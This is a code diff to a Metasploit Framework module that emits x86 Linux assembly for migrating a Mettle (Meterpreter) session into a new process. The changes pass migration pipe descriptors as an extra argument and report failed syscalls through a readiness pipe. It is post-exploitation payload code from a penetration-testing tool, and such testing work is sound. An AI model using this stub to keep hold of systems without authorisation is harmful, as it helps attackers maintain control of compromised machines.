@@ -10,11 +10,14 @@ module Msf
 
     #
     # Duplicates the source Mettle transport and starts a Mettle process image.
+    # @param opts [Hash] Options containing the ELF process image in :payload
+    # @return [String] Assembly for the child process
     #
     def generate_migrate(opts = {})
       entry_offset = elf_entry_point(opts.fetch(:payload))
 
       %(
+      mov ebp, [esp + 12]        ; migration pipe descriptors
       pop ebx                    ; source Mettle pid
       xor ecx, ecx
       mov eax, 434               ; pidfd_open(pid, 0)
@@ -31,10 +34,13 @@ module Msf
       js migrate_failed
 
       mov edi, eax               ; duplicated transport fd
+      mov eax, 6                 ; close source Mettle pidfd
+      int 0x80
       pop esi                    ; process image address
+      pop ebp                    ; migration pipe descriptors
 
       and esp, -16
-      add esp, 64
+      sub esp, 4                 ; align the argc=3 initial stack
       push 0x6d                  ; argv[0] = "m"
       mov ecx, esp
 
@@ -45,14 +51,23 @@ module Msf
       push 7                     ; AT_BASE type
       push ebx                   ; envp terminator
       push ebx                   ; argv terminator
+      push ebp                   ; argv[2] = migration pipe descriptors
       push edi                   ; argv[1] = transport fd
       push ecx                   ; argv[0]
-      push 2                     ; argc
+      push 3                     ; argc
 
       add esi, #{entry_offset}
       jmp esi
 
     migrate_failed:
+      neg eax                    ; report the failed syscall's errno
+      sub esp, 4
+      mov dword [esp], eax
+      mov ebx, dword [ebp]       ; readiness pipe
+      mov ecx, esp
+      mov edx, 4
+      mov eax, 4                 ; write(ready_fd, &errno, 4)
+      int 0x80
       mov eax, 1                 ; exit(1)
       mov ebx, 1
       int 0x80
